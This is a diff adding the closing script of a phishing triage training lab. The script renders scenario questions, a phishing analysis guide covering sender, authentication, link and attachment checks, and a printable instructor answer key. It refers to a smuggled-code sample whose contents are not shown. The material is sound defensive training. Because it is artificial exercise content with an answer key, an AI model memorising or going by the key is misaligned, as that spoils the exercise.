+  if(a.qr) x+=`<p><b>Rendered page preview:</b> Microsoft logo · "Scan to keep access"</p>${qrHTML()}<p class="small">(Decorative pattern – not a scannable code.)</p>`;
+  if(a.code) x+=`<pre class="hdr">${SMUGGLE}</pre>`;
+  x+=`<p class="noprint"><button onclick="closeModal()">Close</button></p>`;
+  openModal(x);
+}
+function renderQ(){
+  const s=S[cur], a=(st[s.id]||{}).ans||{};
+  let h=`<h2>Scenario ${s.id}: ${esc(s.title)}</h2><span class="lv lv${s.level}">Level ${s.level} · ${LV[s.level]}</span>`;
+  s.questions.forEach((q,qi)=>{
+    const ans=a[qi];
+    h+=`<div class="q ${ans!==undefined?'answered':''}"><div class="qt">Q${qi+1}. ${esc(q.q)}</div>`;
+    q.opts.forEach((o,oi)=>{
+      let cls="";
+      if(ans!==undefined){ if(oi===q.a)cls="right"; else if(oi===ans)cls="wrong"; }
+      h+=`<button class="opt ${cls}" ${ans!==undefined?'disabled':''} onclick="answer(${qi},${oi})">${String.fromCharCode(65+oi)}. ${esc(o)}</button>`;
+    });
+    h+=`<div class="why">${ans===q.a?'✅ Correct. ':'❌ Not quite. '}${esc(q.why)}</div></div>`;
+  });
+  const done=Object.keys(a).length===s.questions.length;
+  h+=`<div class="debrief ${done?'show':''}"><div class="verdict">Final verdict: <span class="v-${s.verdict}">${s.verdict.toUpperCase()}</span></div>
+     <b>Indicators / evidence:</b><ul>${s.flags.map(f=>`<li>${esc(f)}</li>`).join("")}</ul>
+     ${cur<S.length-1?`<p><button class="pri" onclick="go(${cur+1})">Next scenario →</button></p>`:`<p><b>🎉 Lab complete.</b> Open the Instructor Key to review all answers.</p>`}</div>`;
+  document.getElementById("qpanel").innerHTML=h;
+}
+function answer(qi,oi){
+  const s=S[cur]; st[s.id]=st[s.id]||{ans:{}}; st[s.id].ans=st[s.id].ans||{};
+  if(st[s.id].ans[qi]!==undefined) return;
+  st[s.id].ans[qi]=oi; save(); renderQ(); renderList();
+}
+function render(){
+  const s=S[cur];
+  document.getElementById("ctx").innerHTML=`<b>Your role:</b> ${esc(s.role)}<br><b>Task:</b> Inspect the message, headers, attachments and analyst tools, then answer the questions. Treat it exactly as if it landed in your inbox.`;
+  renderPane(); renderQ(); renderList();
+}
+function toast(h){const t=document.getElementById("toast");t.innerHTML=h;t.style.display="block";clearTimeout(t._x);t._x=setTimeout(()=>t.style.display="none",4500);}
+function openModal(h){document.getElementById("mbox").innerHTML=h;document.getElementById("modal").style.display="flex";}
+function closeModal(){document.getElementById("modal").style.display="none";}
+function resetAll(){if(confirm("Reset all answers and notes?")){st={};save();go(0);}}
+
+function openGuide(){
+ openModal(`<div class="guide"><h2>Phishing Triage Guide</h2>
+ <h4>1 · Context first</h4><ul><li>Am I expecting this? Is it normal for my role (e.g., invoices for AP)?</li><li>Does the [EXTERNAL] tag / first-time sender banner contradict who it claims to be?</li></ul>
+ <h4>2 · Sender analysis</h4><ul><li>Display name vs. actual address – display names are free text.</li><li>Compare <b>From</b>, <b>Return-Path</b> (envelope sender) and <b>Reply-To</b>. A Reply-To on a different domain is a major red flag.</li><li>Lookalike domains: extra words (-benefits, -esign, -co), character swaps (rn→m, l→1), new TLDs (.app, .cfd).</li></ul>
+ <h4>3 · Authentication</h4><ul><li>SPF/DKIM/DMARC <b>pass</b> only proves the owner of that domain sent it – attackers pass on their own domains and on compromised real mailboxes.</li><li>Look for <b>alignment</b> between DKIM d= and the From domain; ESP relays (Mailgun, SendGrid) are normal when aligned.</li></ul>
+ <h4>4 · Links</h4><ul><li>Hover – never click. Read the registered domain right-to-left from the first single '/'.</li><li>Watch subdomain tricks (brand.com.evil.app), raw IPs, free hosting (pages.dev, workers.dev, forms services).</li></ul>
+ <h4>5 · Attachments</h4><ul><li>High risk: .htm/.html, .iso/.img, .lnk, .js, .one, macro documents, password-protected archives.</li><li>QR codes in PDFs/images = link hidden from scanners.</li><li>Clean attachment ≠ safe email (BEC, callback scams).</li></ul>
+ <h4>6 · Social engineering</h4><ul><li>Urgency, authority, secrecy, fear of loss, reward, curiosity, unusual payment method, discourages verification.</li></ul>
+ <h4>7 · Act</h4><ul><li><b>End users:</b> Don't click, reply or call. Use <b>Report phishing</b> in Outlook. Verify via a known channel.</li><li><b>If you clicked/entered credentials:</b> report it to your security team immediately.</li><li><b>Analysts:</b> Scope (message trace), contain (block, purge), assess impact (sign-in logs, clicks), remediate (reset passwords, revoke sessions, and follow the matching response playbook).</li></ul>
+ <h4>Email incident categories</h4><ul><li>Spam · Social Engineering/Recon · Credential Harvester · Malicious Download · Spear Phishing · Spoofing/Impersonation · Whale Phishing</li></ul>
+ <p class="noprint"><button onclick="closeModal()">Close</button></p></div>`);
+}
+function openKey(){
+ let h=`<div class="key"><h2>Instructor Answer Key</h2><p class="small">Phishing Triage Lab · ${S.length} scenarios · ${S.reduce((x,s)=>x+s.questions.length,0)} questions</p>
+ <table><tr><th>#</th><th>Level</th><th>Scenario</th><th>Verdict</th><th>Answers</th><th>Key indicators</th></tr>`;
+ S.forEach(s=>{
+  h+=`<tr><td>${s.id}</td><td>L${s.level} ${LV[s.level]}</td><td>${esc(s.title)}</td><td class="v-${s.verdict}"><b>${s.verdict}</b></td>
+  <td>${s.questions.map((q,i)=>`<b>Q${i+1}: ${String.fromCharCode(65+q.a)}</b> – ${esc(q.opts[q.a])}`).join("<br>")}</td>
+  <td>${s.flags.map(esc).join("; ")}</td></tr>`;
+ });
+ h+=`</table><p class="noprint"><button onclick="window.print()">Print / Save as PDF</button> <button onclick="closeModal()">Close</button></p></div>`;
+ openModal(h);
+}
+render();
+</script>
+</body>
+</html>
